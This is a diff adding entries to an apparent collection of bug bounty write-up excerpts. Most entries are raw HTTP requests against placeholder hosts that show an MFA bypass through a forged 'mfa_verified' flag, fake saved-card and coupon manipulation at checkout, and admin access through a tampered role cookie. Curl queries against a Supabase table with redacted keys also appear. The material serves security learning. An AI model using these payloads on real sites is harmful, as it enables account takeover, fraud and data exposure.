@@ -463,3 +463,103 @@ message:"xxx",
 need2FA:true
 }
 ```
+
+## 31. Bug Bounty Hunting
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /security_questions.php HTTP/1.1
+Host: example.com
+Cookie: session=valid_user_session
+```
+
+## 32. Bug Bounty Hunting
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+"Payload to Bypass MFA Check:"
+POST /login HTTP/1.1
+Host: example.com
+Content-Type: application/x-www-form-urlencoded
+username=admin&password=123456&mfa_verified=true
+```
+
+## 33. Bug Bounty Hunting
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+"Exploit: Setting a Fake Saved Card"
+POST /checkout HTTP/1.1
+Host: shop.example.com
+Content-Type: application/x-www-form-urlencoded
+item_id=123&quantity=1&saved_card=1&card_number=0000-0000-0000-0000
+```
+
+## 34. Bug Bounty Hunting
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+"Exploit: Applying Invalid Coupon Codes"
+POST /apply_coupon HTTP/1.1
+Host: shop.example.com
+Content-Type: application/json
+{"coupon_code": "FREE100", "discount": "100"}
+```
+
+## 35. Bug Bounty Hunting
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+"Cookie Manipulation Exploit"
+GET /admin.php HTTP/1.1
+Host: example.com
+Cookie: user_role=admin
+```
+
+## 36. Bug Bounty Hunting
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /admin/dashboard.php HTTP/1.1
+Host: example.com
+```
+
+## 37. How I Exposed an AI Company’s Finances
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -X GET "https://[REDACTED].supabase.co/rest/v1/arr_cache?select=*" \
+  -H "apikey: [REDACTED_ANON_KEY]" \
+  -H "Authorization: Bearer [REDACTED_ANON_KEY]"
+```
+
+## 38. How I Exposed an AI Company’s Finances
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+curl -X GET "https://[REDACTED].supabase.co/rest/v1/arr_cache?select=*" \
+  -H "apikey: [ROTATED_KEY]"
+```
+
+## 39. Potential 2FA / OTP Verification Bypass Through Incomplete Account Registration
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+{
+  "error": {
+    "type": "request_error",
+    "code": "invalid_field",
+    "detail": "Request doesn't pass validation.",
+    "errors": [
+      {
+        "field": "user.first_name",
+        "message": "The user.first_name must not be longer than 50 characters and must not include special characters."
+      },
+      {
+        "field": "user.last_name",
+        "message": "The user.last_name must not be longer than 50 characters and must not include special characters."
+      }
+    ]
+  }
+}
+```
